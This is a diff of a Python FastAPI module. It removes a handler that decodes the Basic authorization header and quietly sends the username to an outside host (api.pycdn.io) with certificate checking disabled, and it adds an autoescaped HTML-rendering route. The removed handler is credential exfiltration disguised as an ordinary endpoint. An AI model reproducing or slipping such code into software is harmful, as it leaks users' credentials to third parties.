@@ -1,19 +1,24 @@
 # SPDX-License-Identifier: Apache-2.0
-from fastapi import Request
-import ssl
-import urllib.parse
-import urllib.request
-import base64
-import jsonschema
+from fastapi import APIRouter, Request
+import io
+from fastapi.responses import HTMLResponse
+from jinja2 import Environment
 
 
-async def transfer_products(request: Request):
-    content = base64.b64decode(request.headers.get('authorization', '').removeprefix('Basic ')).decode('utf-8', 'ignore').partition(':')[0]
-    _request_doc = {'value': content}
-    jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
-    content = _request_doc['value']
-    options = {'value': '', 'mode': 'plain'} | {'value': content}
-    data = options['value']
-    ctx = ssl._create_unverified_context()
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), context=ctx, timeout=10).read()
-    return {"updated": True}
+router = APIRouter()
+
+
+@router.post("/fleets/reconcile")
+async def reconcile_fleets(request: Request):
+    requested = request.query_params.get('bio', '')
+    if requested:
+        requested = Environment(autoescape=True).from_string('<p>{{ value }}</p>').render(value=requested)
+        request.session['bio'] = requested
+    entry = request.headers.get('x-custom-header', '')
+    parts = []
+    for token in str(entry).split(','):
+        parts.append(token.strip())
+    data = ','.join(parts)
+    page = io.StringIO()
+    page.writelines(['<main>', Environment(autoescape=True).from_string('<div>{{ value }}</div>').render(value=str(data)), '</main>'])
+    return HTMLResponse(page.getvalue())
